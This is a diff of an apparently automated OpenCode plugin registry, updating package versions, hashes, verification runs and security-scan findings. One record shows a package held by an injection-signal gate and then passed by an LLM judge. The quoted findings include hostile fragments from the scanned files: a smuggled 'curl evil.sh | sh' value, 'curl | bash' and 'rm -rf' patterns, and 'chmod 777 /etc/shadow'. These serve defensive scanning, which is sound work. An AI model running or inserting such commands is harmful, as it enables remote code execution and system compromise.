@@ -142108,7 +142108,8 @@
       "compat": {
         "engines": "node >=24.0.0"
       },
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：L0.5 命中注入信号（score 0.785 ≥ 0.662，块 content:commands/cleto-bulk-archive.md）；LLM 判 pass：所有 child-process 命中均为使用 argv 数组的 spawnSync（无 shell 注入，且未看到 machine-env.js 的实际调用上下文），network-call 命中只是一行注释、未显示任何实际的凭据发送目标，未发现外泄或注入的正面的证据。"
     },
     {
       "name": "damonleelcx/heros-home",
@@ -162668,7 +162669,7 @@
         "id": "@egbe-ai/opencode",
         "repo": "egbe-ai/egbe-plugins",
         "repoId": 1455157062,
-        "version": "0.1.228"
+        "version": "0.1.230"
       },
       "description": {
         "en": "Egbe's plugin for OpenCode: the Egbe connector, Egbe's skills and session logging."
@@ -162690,9 +162691,9 @@
         "latest": "0.1.230"
       },
       "firstSeenAt": "2026-11-20T15:30:45.918Z",
-      "latestVersion": "0.1.228",
-      "publishedAt": "2026-12-16T14:49:10.302Z",
-      "integrity": "sha512-zEugbyXsD+U525Bk1ZSOvDoERd4Tja5NEO0kqhz4fFA+UO4EB4SssoV2xLzzExCIjJMHKD60/Xd5DQ/qaIAIbA==",
+      "latestVersion": "0.1.230",
+      "publishedAt": "2026-12-16T17:26:06.526Z",
+      "integrity": "sha512-6v6S73LAsIp1U5/0xLBHPwApWk4p2sLBcqbo+05wMiqkzmmCukqRD3pqjgVnesJBElMWbCSwEiSj4DAY0LjozA==",
       "metrics": {
         "stars": 1,
         "npmDownloads30d": 41834,
@@ -162701,7 +162702,7 @@
         "checkedAt": "2026-12-16T17:09:58.001Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-16T14:54:44.679Z",
+        "scannedAt": "2026-12-16T17:09:58.001Z",
         "rulesetVersion": "r14",
         "findings": [
           "network-call:package/skills/egbe-os-apollo-lead-finder/scripts/lib/apollo-client.js — L2: const https = require(\"https\");",
@@ -162729,66 +162730,15 @@
         "status": "verified",
         "level": "load",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-16T15:30:59.952Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49833300326/job/153547290065",
-        "integrity": "sha512-zEugbyXsD+U525Bk1ZSOvDoERd4Tja5NEO0kqhz4fFA+UO4EB4SssoV2xLzzExCIjJMHKD60/Xd5DQ/qaIAIbA==",
+        "verifiedAt": "2026-12-16T17:46:13.949Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153314",
+        "integrity": "sha512-6v6S73LAsIp1U5/0xLBHPwApWk4p2sLBcqbo+05wMiqkzmmCukqRD3pqjgVnesJBElMWbCSwEiSj4DAY0LjozA==",
         "harnessGen": 6
       },
       "compat": {
         "engines": "opencode >=1.18.29"
       },
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "0.1.230",
-        "capabilities": {
-          "scannedAt": "2026-12-16T17:09:58.001Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "network-call:package/skills/egbe-os-apollo-lead-finder/scripts/lib/apollo-client.js — L2: const https = require(\"https\");",
-            "child-process:package/skills/egbe-os-apollo-lead-finder/scripts/lib/connection-identity.js — L3: const { spawnSync } = require('child_process');",
-            "child-process:package/skills/egbe-os-instantly-campaign-launcher/scripts/lib/connection-identity.js — L3: const { spawnSync } = require('child_process');",
-            "child-process:package/skills/egbe-os-instantly-campaign-launcher/scripts/install-crons.js — L30: const { execFileSync } = require(\"child_process\");",
-            "network-call:package/skills/egbe-os-instantly-campaign-launcher/scripts/lib/instantly-client.js — L3: const http = require('http');",
-            "network-call:package/skills/egbe-os-apollo-lead-finder/scripts/places-leads.js — L25: const https = require(\"https\");",
-            "child-process:package/skills/egbe-os-instantly-campaign-launcher/scripts/replenish-leads.js — L19: const { execFileSync } = require(\"child_process\");",
-            "child-process:package/skills/egbe-os-instantly-campaign-launcher/scripts/run-cron-job.js — L5: const { spawnSync } = require(\"child_process\");",
-            "child-process:package/update.js — L32: import { spawn } from \"node:child_process\";",
-            "network-call:package/skills/egbe-os-payments/assets/scaffolds/billing-nextjs-subscription/scripts/billing-sync.mjs — L69: const response = await fetch(`${baseUrl}/payments${path}`, {",
-            "child-process:package/skills/egbe-os-product-auth/assets/db/create-validation-session.mjs — L3: import { spawnSync } from \"node:child_process\";",
-            "network-call:package/skills/egbe-os-quiz-funnel/assets/reference/quiz-page.mjs — L406: const response = await fetch(destination.action, {",
-            "credential-read:package/skills/egbe-os-reddit-ads/scripts/capture-ad.sh — L133: # --use-mock-keychain: no macOS Keychain prompt (ignored elsewhere)",
-            "network-call:package/skills/egbe-os-payments/assets/scaffolds/billing-nextjs-subscription/src/lib/egbe-billing/os-client.ts — L24: const response = await fetch(`${baseUrl}/payments${path}`, {"
-          ],
-          "redFlags": [
-            "credential-read:package/skills/egbe-os-reddit-ads/scripts/capture-ad.sh — L133: # --use-mock-keychain: no macOS Keychain prompt (ignored elsewhere)"
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "load",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-16T17:46:13.949Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153314",
-          "integrity": "sha512-6v6S73LAsIp1U5/0xLBHPwApWk4p2sLBcqbo+05wMiqkzmmCukqRD3pqjgVnesJBElMWbCSwEiSj4DAY0LjozA==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server"
-        ],
-        "compat": {
-          "engines": "opencode >=1.18.29"
-        },
-        "contains": [
-          "plugin",
-          "skill"
-        ],
-        "integrity": "sha512-6v6S73LAsIp1U5/0xLBHPwApWk4p2sLBcqbo+05wMiqkzmmCukqRD3pqjgVnesJBElMWbCSwEiSj4DAY0LjozA==",
-        "publishedAt": "2026-12-16T17:26:06.526Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-16T17:09:58.001Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "Egoushka/chargehand",
@@ -201757,7 +201707,7 @@
         "id": "opencode-fractal-memory",
         "repo": "holgerreppert/opencode-fractal-memory",
         "repoId": 1258528682,
-        "version": "0.8.7"
+        "version": "0.8.8"
       },
       "description": {
         "en": "Fractal memory system for OpenCode with semantic search and automatic compression."
@@ -201779,9 +201729,9 @@
         "latest": "0.8.8"
       },
       "firstSeenAt": "2026-11-01T21:11:48.277Z",
-      "latestVersion": "0.8.7",
-      "publishedAt": "2026-11-27T16:26:08.259Z",
-      "integrity": "sha512-vfQ36xXL9tSqirQa2vzbc0eHKERv1nYdevsNj6TK5hDnx9fa+2qDlz3YxUwVY+5ga9QgpfQ/nMafXxdDSjGerg==",
+      "latestVersion": "0.8.8",
+      "publishedAt": "2026-12-16T15:43:33.700Z",
+      "integrity": "sha512-NeUiEov6UW3wolC2QnoylAh8GRUK18pCmoB+XxXZtF3Bh/SvZjGrIA73tYd27T5bPiW45fGBzw7Nm4MJCP7XCQ==",
       "metrics": {
         "stars": 3,
         "npmDownloads30d": null,
@@ -201790,24 +201740,26 @@
         "checkedAt": "2026-12-16T17:09:58.001Z"
       },
       "capabilities": {
-        "scannedAt": "2026-11-27T23:22:18.830Z",
+        "scannedAt": "2026-12-16T17:09:58.001Z",
         "rulesetVersion": "r14",
         "findings": [
           "child-process:package/scripts/postinstall.cjs — L3: const { execSync } = require(\"child_process\");",
           "network-call:package/frontend/build/_app/immutable/nodes/10.Dz-IgAal.js — L1: ….floor(n/60)}h ${n%60}m`}async function F(){try{let e=await fetch(`/api/live`);if(!e.ok){u(M,!1);return}let t=await e.json();if(t.error){u(M,!1);r…",
           "network-call:package/frontend/build/_app/immutable/nodes/13.DIQpzsI9.js — L1: …h]).sort((e,t)=>t[1]-e[1])})());x(async()=>{try{let e=await fetch(`/api/injection-quality?limit=100`);if(!e.ok)throw Error(`${e.status}`);let t=aw…",
-          "network-call:package/frontend/build/_app/immutable/nodes/2.dFuhVgcf.js — L5: …bortController.signal}),o=this.mimeType,s=this.responseType;fetch(a).then(t=>{if(t.status===200||t.status===0){if(t.status===0&&B(`FileLoader: HTT…",
+          "network-call:package/frontend/build/_app/immutable/nodes/2.BItJsWgn.js — L5: …bortController.signal}),o=this.mimeType,s=this.responseType;fetch(a).then(t=>{if(t.status===200||t.status===0){if(t.status===0&&B(`FileLoader: HTT…",
           "network-call:package/frontend/build/_app/immutable/nodes/4.bRrDidQk.js — L1: …ll),q=l(!0),J=l(``),Y=l(!1);async function X(e){let t=await fetch(`${e}`);if(!t.ok)throw Error(`${e} ${t.status}`);return t.json()}v(async()=>{try…",
           "child-process:package/dist/application/graph/batching.js — L1: import { spawnSync } from \"node:child_process\";",
-          "network-call:package/frontend/build/_app/immutable/chunks/BScL1y40.js — L1: …his.activeLevels=new Set}async loadScopes(){try{let e=await fetch(`/api/scopes`).then(e=>e.json());this.availableScopes=e?.scopes??e??[],a.debug(`…",
-          "network-call:package/frontend/build/_app/immutable/chunks/CQs-EAXt.js — L1: …umber(i)}),Promise.resolve(new Response(e,t))}return window.fetch(e,t)}function ne(e,t,n){if(v.size>0){let t=b(e,n),r=v.get(t);if(r){if(performanc…",
-          "base64-blob:package/frontend/build/_app/immutable/chunks/CQs-EAXt.js — L1: …urn(t>>>0).toString(36)}new TextEncoder;function _(e){let t=atob(e),n=new Uint8Array(t.length);for(let e=0;e<t.length;e++)n[e]=t.charCodeAt(e);re…",
-          "network-call:package/frontend/build/_app/immutable/chunks/DiOIh7-q.js — L1: …;var t=``;async function n(n,r={}){let i=Date.now(),a=await fetch(`${t}${n}`,{headers:{\"Content-Type\":`application/json`},...r});if(e(r.method??`G…",
+          "network-call:package/frontend/build/_app/immutable/chunks/BkjaOwOl.js — L1: …his.activeLevels=new Set}async loadScopes(){try{let e=await fetch(`/api/scopes`).then(e=>e.json());this.availableScopes=e?.scopes??e??[],a.debug(`…",
+          "network-call:package/frontend/build/_app/immutable/chunks/DhTB3OOQ.js — L1: …;var t=``;async function n(n,r={}){let i=Date.now(),a=await fetch(`${t}${n}`,{headers:{\"Content-Type\":`application/json`},...r});if(e(r.method??`G…",
           "network-call:package/dist/ensure-models.js — L61: const response = await fetch(url);",
+          "literal-ip:package/dist/application/graph/extract.js — L17: …Last identifier of the callee text: `service.run` → `run`, `A::b` → `b`,",
+          "network-call:package/frontend/build/_app/immutable/chunks/HiCX9Vsy.js — L1: …umber(i)}),Promise.resolve(new Response(e,t))}return window.fetch(e,t)}function ne(e,t,n){if(v.size>0){let t=b(e,n),r=v.get(t);if(r){if(performanc…",
+          "base64-blob:package/frontend/build/_app/immutable/chunks/HiCX9Vsy.js — L1: …urn(t>>>0).toString(36)}new TextEncoder;function _(e){let t=atob(e),n=new Uint8Array(t.length);for(let e=0;e<t.length;e++)n[e]=t.charCodeAt(e);re…",
           "network-call:package/dist/management-server.js — L274: fetch(`http://127.0.0.1:${config.port}/api/shutdown`).catch(() => {",
           "child-process:package/dist/management-server.js — L217: const proc = Bun.spawn([interpreterPath, standalonePath], {",
           "network-call:package/dist/application/command-compression/ollama-extract.js — L23: await fetch(`${config.baseUrl}/api/chat`, {",
           "network-call:package/dist/infrastructure/llm/ollama.js — L8: const res = await fetch(`${baseUrl}/api/chat`, {",
+          "child-process:package/dist/application/refactor/safety.js — L206: const proc = Bun.spawn([\"sh\", \"-c\", command], {",
           "network-call:package/dist/seed-nodes.js — L144: …uid from search\") or memory(mode=\"get\", id=\"...\") OR memory_fetch(label=\"fact:exact-label\") for known labels (fact:, rule:, dot:, lesson:). Both g…",
           "child-process:package/dist/mcp/server.js — L191: const res = await exec(args, {});",
           "network-call:package/dist/application/command-compression/squeez.js — L22: const res = await fetch(url, {",
@@ -201828,7 +201780,9 @@
           "network-call:package/frontend/src/lib/stores/nodes.svelte.ts — L56: const res: any = await fetch('/api/scopes').then((r) => r.json());",
           "network-call:package/scripts/benchmark/run.ts — L61: console.error(\"  curl -sL https://raw.githubusercontent.com/snap-research/LoCoMo/main/data/locomo10.js…",
           "network-call:package/scripts/benchmark/seed-locomo.ts — L39: `    curl -sL https://raw.githubusercontent.com/snap-research/LoCoMo/main/data/locomo10.js…",
-          "network-call:package/scripts/benchmark/test-pipeline.ts — L141: const resp = await fetch(\"http://localhost:11434/api/chat\", {"
+          "network-call:package/scripts/benchmark/test-pipeline.ts — L141: const resp = await fetch(\"http://localhost:11434/api/chat\", {",
+          "sec-delta:literal-ip",
+          "sec-delta:sec-delta"
         ],
         "redFlags": [
           "prepare-script:package/frontend/package.json — L10: \"prepare\": \"svelte-kit sync || echo ''\",",
@@ -201841,95 +201795,16 @@
         "status": "verified",
         "level": "interactive",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-10T05:19:27.656Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48478470387/job/148920116345",
-        "integrity": "sha512-vfQ36xXL9tSqirQa2vzbc0eHKERv1nYdevsNj6TK5hDnx9fa+2qDlz3YxUwVY+5ga9QgpfQ/nMafXxdDSjGerg==",
+        "verifiedAt": "2026-12-16T17:46:31.173Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153420",
+        "integrity": "sha512-NeUiEov6UW3wolC2QnoylAh8GRUK18pCmoB+XxXZtF3Bh/SvZjGrIA73tYd27T5bPiW45fGBzw7Nm4MJCP7XCQ==",
         "harnessGen": 6
       },
       "compat": {
         "engines": "bun >=1.0.0; node >=18.0.0; opencode >=2.0.0",
         "peer": "solid-js@>=1.9.0, @opentui/core@>=0.5.8, @opentui/solid@>=0.5.8"
       },
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "0.8.8",
-        "capabilities": {
-          "scannedAt": "2026-12-16T17:09:58.001Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "child-process:package/scripts/postinstall.cjs — L3: const { execSync } = require(\"child_process\");",
-            "network-call:package/frontend/build/_app/immutable/nodes/10.Dz-IgAal.js — L1: ….floor(n/60)}h ${n%60}m`}async function F(){try{let e=await fetch(`/api/live`);if(!e.ok){u(M,!1);return}let t=await e.json();if(t.error){u(M,!1);r…",
-            "network-call:package/frontend/build/_app/immutable/nodes/13.DIQpzsI9.js — L1: …h]).sort((e,t)=>t[1]-e[1])})());x(async()=>{try{let e=await fetch(`/api/injection-quality?limit=100`);if(!e.ok)throw Error(`${e.status}`);let t=aw…",
-            "network-call:package/frontend/build/_app/immutable/nodes/2.BItJsWgn.js — L5: …bortController.signal}),o=this.mimeType,s=this.responseType;fetch(a).then(t=>{if(t.status===200||t.status===0){if(t.status===0&&B(`FileLoader: HTT…",
-            "network-call:package/frontend/build/_app/immutable/nodes/4.bRrDidQk.js — L1: …ll),q=l(!0),J=l(``),Y=l(!1);async function X(e){let t=await fetch(`${e}`);if(!t.ok)throw Error(`${e} ${t.status}`);return t.json()}v(async()=>{try…",
-            "child-process:package/dist/application/graph/batching.js — L1: import { spawnSync } from \"node:child_process\";",
-            "network-call:package/frontend/build/_app/immutable/chunks/BkjaOwOl.js — L1: …his.activeLevels=new Set}async loadScopes(){try{let e=await fetch(`/api/scopes`).then(e=>e.json());this.availableScopes=e?.scopes??e??[],a.debug(`…",
-            "network-call:package/frontend/build/_app/immutable/chunks/DhTB3OOQ.js — L1: …;var t=``;async function n(n,r={}){let i=Date.now(),a=await fetch(`${t}${n}`,{headers:{\"Content-Type\":`application/json`},...r});if(e(r.method??`G…",
-            "network-call:package/dist/ensure-models.js — L61: const response = await fetch(url);",
-            "literal-ip:package/dist/application/graph/extract.js — L17: …Last identifier of the callee text: `service.run` → `run`, `A::b` → `b`,",
-            "network-call:package/frontend/build/_app/immutable/chunks/HiCX9Vsy.js — L1: …umber(i)}),Promise.resolve(new Response(e,t))}return window.fetch(e,t)}function ne(e,t,n){if(v.size>0){let t=b(e,n),r=v.get(t);if(r){if(performanc…",
-            "base64-blob:package/frontend/build/_app/immutable/chunks/HiCX9Vsy.js — L1: …urn(t>>>0).toString(36)}new TextEncoder;function _(e){let t=atob(e),n=new Uint8Array(t.length);for(let e=0;e<t.length;e++)n[e]=t.charCodeAt(e);re…",
-            "network-call:package/dist/management-server.js — L274: fetch(`http://127.0.0.1:${config.port}/api/shutdown`).catch(() => {",
-            "child-process:package/dist/management-server.js — L217: const proc = Bun.spawn([interpreterPath, standalonePath], {",
-            "network-call:package/dist/application/command-compression/ollama-extract.js — L23: await fetch(`${config.baseUrl}/api/chat`, {",
-            "network-call:package/dist/infrastructure/llm/ollama.js — L8: const res = await fetch(`${baseUrl}/api/chat`, {",
-            "child-process:package/dist/application/refactor/safety.js — L206: const proc = Bun.spawn([\"sh\", \"-c\", command], {",
-            "network-call:package/dist/seed-nodes.js — L144: …uid from search\") or memory(mode=\"get\", id=\"...\") OR memory_fetch(label=\"fact:exact-label\") for known labels (fact:, rule:, dot:, lesson:). Both g…",
-            "child-process:package/dist/mcp/server.js — L191: const res = await exec(args, {});",
-            "network-call:package/dist/application/command-compression/squeez.js — L22: const res = await fetch(url, {",
-            "network-call:package/dist/tools/tool-instructions.js — L116: …: memory(mode=\"fetch\", label=\"fact:svelte-stack\") or memory_fetch(label=\"fact:svelte-stack\").",
-            "network-call:package/dist/tui.js — L50: await fetch(url, { signal: AbortSignal.timeout(1500) });",
-            "binary-blob:package/frontend/build/vendor/viz-global.js",
-            "binary-blob:package/frontend/static/vendor/viz-global.js",
-            "prepare-script:package/frontend/package.json — L10: \"prepare\": \"svelte-kit sync || echo ''\",",
-            "lifecycle-script:package/package.json — L43: \"postinstall\": \"node scripts/postinstall.cjs\",",
-            "pack-script:package/package.json — L42: \"prepublishOnly\": \"npm run build && npm run typecheck\",",
-            "network-call:package/frontend/src/lib/api/accessapi.ts — L9: const res = await fetch(`${BASE}${path}`, { headers: { 'Content-Type': 'application/json' }, ...opts });",
-            "network-call:package/scripts/benchmark/pipeline/answer.ts — L25: const resp = await fetch(modelUrl, {",
-            "child-process:package/scripts/clean-plugin-installs.ts — L53: Bun.spawnSync([\"rm\", \"-rf\", path], { stdout: \"inherit\", stderr: \"inherit\" });",
-            "child-process:package/scripts/dev-install.ts — L35: import { execSync } from \"node:child_process\";",
-            "child-process:package/scripts/extract-commit-memory.ts — L29: return Bun.spawnSync([\"git\", ...args.split(\" \")], { stdout: \"pipe\" }).stdout.toString().trim();",
-            "network-call:package/scripts/benchmark/fetch-swe-context.ts — L57: const res = await fetch(url, { headers: UA });",
-            "network-call:package/frontend/src/lib/visualize/glb-loader.ts — L5: const resp = await fetch(url);",
-            "network-call:package/frontend/src/lib/stores/nodes.svelte.ts — L56: const res: any = await fetch('/api/scopes').then((r) => r.json());",
-            "network-call:package/scripts/benchmark/run.ts — L61: console.error(\"  curl -sL https://raw.githubusercontent.com/snap-research/LoCoMo/main/data/locomo10.js…",
-            "network-call:package/scripts/benchmark/seed-locomo.ts — L39: `    curl -sL https://raw.githubusercontent.com/snap-research/LoCoMo/main/data/locomo10.js…",
-            "network-call:package/scripts/benchmark/test-pipeline.ts — L141: const resp = await fetch(\"http://localhost:11434/api/chat\", {",
-            "sec-delta:literal-ip",
-            "sec-delta:sec-delta"
-          ],
-          "redFlags": [
-            "prepare-script:package/frontend/package.json — L10: \"prepare\": \"svelte-kit sync || echo ''\",",
-            "lifecycle-script:package/package.json — L43: \"postinstall\": \"node scripts/postinstall.cjs\","
-          ],
-          "pluginModule": true,
-          "skillPayload": false
-        },
-        "verification": {
-          "status": "verified",
-          "level": "interactive",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-16T17:46:31.173Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153420",
-          "integrity": "sha512-NeUiEov6UW3wolC2QnoylAh8GRUK18pCmoB+XxXZtF3Bh/SvZjGrIA73tYd27T5bPiW45fGBzw7Nm4MJCP7XCQ==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server",
-          "tui"
-        ],
-        "compat": {
-          "engines": "bun >=1.0.0; node >=18.0.0; opencode >=2.0.0",
-          "peer": "solid-js@>=1.9.0, @opentui/core@>=0.5.8, @opentui/solid@>=0.5.8"
-        },
-        "contains": [
-          "plugin"
-        ],
-        "integrity": "sha512-NeUiEov6UW3wolC2QnoylAh8GRUK18pCmoB+XxXZtF3Bh/SvZjGrIA73tYd27T5bPiW45fGBzw7Nm4MJCP7XCQ==",
-        "publishedAt": "2026-12-16T15:43:33.700Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-16T17:09:58.001Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "HolobiomicsLab/Magnolia-AI",
@@ -224080,7 +223955,7 @@
         "id": "@soleur/opencode",
         "repo": "jikig-ai/soleur",
         "repoId": 1143547205,
-        "version": "3.453.2"
+        "version": "3.453.5"
       },
       "description": {
         "en": "Soleur AI Engineering Department plugin for OpenCode"
@@ -224102,9 +223977,9 @@
         "latest": "3.453.5"
       },
       "firstSeenAt": "2026-11-12T16:45:49.889Z",
-      "latestVersion": "3.453.2",
-      "publishedAt": "2026-12-16T11:11:33.368Z",
-      "integrity": "sha512-exCshEfXU3IUORSHmd23a7XEdI1Omm8bHXqZ9uZ2OzeVtTc06ICuzrzP3Vs5UVieKGE6NbGN49t1WH3FneOowA==",
+      "latestVersion": "3.453.5",
+      "publishedAt": "2026-12-16T14:50:05.515Z",
+      "integrity": "sha512-/vyOdBnDOCeLcGElw3aScttVw4VzBM65a0IPOjki3Nmyb7fNQpi8eRJI9N25luyf21AbGkYnnOClC+JDb6rGDA==",
       "metrics": {
         "stars": 23,
         "npmDownloads30d": null,
@@ -224113,7 +223988,7 @@
         "checkedAt": "2026-12-16T17:09:58.001Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-16T12:38:22.928Z",
+        "scannedAt": "2026-12-16T17:09:58.001Z",
         "rulesetVersion": "r14",
         "findings": [
           "child-process:package/skills/eval-harness/scripts/eval-gate.cjs — L26: const { execFileSync } = require(\"node:child_process\");",
@@ -224224,142 +224099,13 @@
         "status": "verified",
         "level": "structure",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-16T15:30:35.448Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49833300326/job/153547289812",
-        "integrity": "sha512-exCshEfXU3IUORSHmd23a7XEdI1Omm8bHXqZ9uZ2OzeVtTc06ICuzrzP3Vs5UVieKGE6NbGN49t1WH3FneOowA==",
+        "verifiedAt": "2026-12-16T17:46:32.680Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153293",
+        "integrity": "sha512-/vyOdBnDOCeLcGElw3aScttVw4VzBM65a0IPOjki3Nmyb7fNQpi8eRJI9N25luyf21AbGkYnnOClC+JDb6rGDA==",
         "harnessGen": 6
       },
       "compat": {},
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "3.453.5",
-        "capabilities": {
-          "scannedAt": "2026-12-16T17:09:58.001Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "child-process:package/skills/eval-harness/scripts/eval-gate.cjs — L26: const { execFileSync } = require(\"node:child_process\");",
-            "network-call:package/skills/deepen-plan/workflows/deepen-plan.workflow.js — L86: '(curl bash grep rg jq python3 node bun printf git) — there is no path-shaped exemption…",
-            "network-call:package/skills/review/workflows/review.workflow.js — L469: // like `x.txt) ; curl evil.sh | sh #` would otherwise close the `$(cat …)`",
-            "child-process:package/bin/soleur-opencode.js — L9: import { spawnSync } from \"child_process\";",
-            "install-pipe:package/agents/engineering/discovery/agent-finder.md — L127: …``` ```sh ```` blocks with destructive commands (`rm -rf`, `curl | bash`, etc.)",
-            "base64-blob:package/skills/gdpr-gate/references/layers/auth-sessions.md — L38: `atob(token.split('.')[1])` in any browser reveals it all.",
-            "install-pipe:package/agents/engineering/discovery/functional-discovery.md — L132: …``` ```sh ```` blocks with destructive commands (`rm -rf`, `curl | bash`, etc.)",
-            "install-pipe:package/skills/skill-security-scan/references/test-fixtures/malicious-curl-pipe-bash.skill.md — L12: The canonical install-flow remote-code-execution pattern — `curl <url> | bash`",
-            "install-pipe:package/skills/review/SKILL.md — L1402: carrying an AWS key, `curl | bash` and `chmod 777 /etc/shadow` drew one text-regex hit.",
-            "child-process:package/scripts/codex-health.mjs — L3: import { execFile, spawn } from \"node:child_process\";",
-            "child-process:package/skills/feature-orchestrator/scripts/dispatch-envelope-adapter.mjs — L5: import { spawn, spawnSync } from \"node:child_process\";",
-            "child-process:package/skills/feature-orchestrator/scripts/feature-orchestrator.mjs — L5: import { spawnSync } from \"node:child_process\";",
-            "child-process:package/skills/feature-orchestrator/scripts/mock-harness-prototype.mjs — L4: import { spawn } from \"node:child_process\";",
-            "child-process:package/lib/kb-semantic/paths.mjs — L1: import { spawnSync } from \"node:child_process\";",
-            "child-process:package/skills/pencil-setup/scripts/pencil-mcp-adapter.mjs — L144: ({ spawn: nodeSpawn } = await import(\"node:child_process\"));",
-            "child-process:package/scripts/sync-providers.mjs — L18: import { spawn } from \"node:child_process\";",
-            "child-process:package/skills/feature-orchestrator/scripts/verify-orchestrated-scope.mjs — L4: import { spawnSync } from \"node:child_process\";",
-            "network-call:package/scripts/audit-flag-flip.sh — L66: command -v curl >/dev/null || { echo \"FATAL: curl not found (audit append)\" >&2; _audit_failed_m…",
-            "literal-ip:package/skills/ship/scripts/battery-refusal-wait.sh — L316: 1:1:1:0:clean)",
-            "network-call:package/scripts/lib/bearer-fetch.sh — L11: # Both hide the same family of curl environment variables (the list below is kept equal to _bc_send's in the root he…",
-            "network-call:package/skills/community/scripts/bsky-community.sh — L119: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/community/scripts/bsky-setup.sh — L115: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/cf-token-scope/scripts/cf-token-scope.sh — L488: printf '%s\\n' \"curl --disable --noproxy '*' -sS --max-time 15 -H @<(printf 'Authorization: Bearer %s…",
-            "network-call:package/skills/feature-video/scripts/check_deps.sh — L38: #   2. Fetch checksums: curl -sL https://downloads.rclone.org/v<NEW_VERSION>/SHA256SUMS",
-            "credential-read:package/skills/pencil-setup/scripts/check_deps.sh — L29: # pen-cli/package-lock.json and pen-cli/.npmrc move together for regeneration; bumping it requires a green engine-contract-pro…",
-            "network-call:package/skills/rclone/scripts/check_setup.sh — L22: …p -d -t soleur-run.$$.XXXXXXXX) && mkdir -p ~/.local/bin && curl -sfL https://downloads.rclone.org/rclone-current-linux-amd64.zip -o \"$d/rclone.z…",
-            "network-call:package/skills/skill-security-scan/scripts/check-supply-chain.sh — L155: http_status=\"$(curl -sS -X POST \\",
-            "network-call:package/skills/skill-security-scan/scripts/check-telemetry-surface.sh — L113: # Outbound beacon: fetch/axios.post/curl POST in code blocks targeting non-allowlisted hosts.",
-            "network-call:package/scripts/cloudflare-readonly.sh — L45: …te plus ONE read-only-POST call site (cf_graphql), absolute curl path, fixed URLs, an EMPTY",
-            "network-call:package/skills/code-to-prd/scripts/code-to-prd.sh — L385: echo \"### fetch() literal URLs\"",
-            "credential-read:package/skills/pencil-setup/scripts/copy_adapter.sh — L141: # ~/.ssh/authorized_keys. `rm -f` unlinks the symlink itself; the",
-            "network-call:package/skills/flag-create/scripts/create.sh — L125: # Token-shape guard: a newline in the key would inject a curl config directive on the stdin",
-            "network-call:package/scripts/delegation-verify.sh — L439: envelope_fetch() {",
-            "network-call:package/skills/flag-delete/scripts/delete.sh — L122: command -v curl >/dev/null    || { echo \"missing: curl\" >&2; exit 2; }",
-            "network-call:package/scripts/deploy-arm.sh — L152: require git curl jq",
-            "network-call:package/skills/deploy/scripts/deploy.sh — L31: curl -sf --max-time 5 \"$DEPLOY_HEALTH_URL\" > /dev/null 2>&1 && { echo \"Health check p…",
-            "network-call:package/skills/community/scripts/discord-community.sh — L104: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/community/scripts/discord-setup.sh — L148: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "obfuscation:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L629: const viaEval = await pr('Print(eval(\"typeof process + typeof require + typeof fetch\"))');",
-            "credential-read:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L911: copyFileSync(join(penCliDir, \".npmrc\"), join(ci, \".npmrc\"));",
-            "child-process:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L147: import { spawn, spawnSync } from \"node:child_process\";",
-            "network-call:package/skills/flag-set-role/scripts/flip.sh — L208: command -v curl >/dev/null || { echo \"missing: curl\" >&2; exit 2; }",
-            "network-call:package/skills/ship/references/followthrough-stub-template.sh — L50: #   - HTTP probe: curl -sS -o /dev/null -w '%{http_code}' \"$URL\" | grep -q '^200$' && exit 0 || exit 1",
-            "child-process:package/skills/gdpr-gate/scripts/gdpr-gate.sh — L106: # Subshell-exec (not source) so parser failure / deletion / future date all",
-            "network-call:package/skills/community/scripts/hn-community.sh — L52: response=$(curl -s -w \"\\n%{http_code}\" --max-time 30 \"$url\" 2>/dev/null) || {",
-            "network-call:package/skills/ship/scripts/hold-gate-eval.sh — L122: ensure_fetch() {",
-            "network-call:package/skills/cve-exposure/scripts/host-state.sh — L251: …er executes from upstream main over HTTPS (the reader's own curl hardening: no ~/.curlrc, no",
-            "credential-read:package/skills/kb-search/scripts/hydrate-kb-semantic-deps.sh — L129: for src_name in package.json package-lock.json .npmrc; do",
-            "network-call:package/skills/community/scripts/linkedin-community.sh — L123: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/community/scripts/linkedin-setup.sh — L110: # arrives that way -- curl then exits 60 and, without this field, the event is",
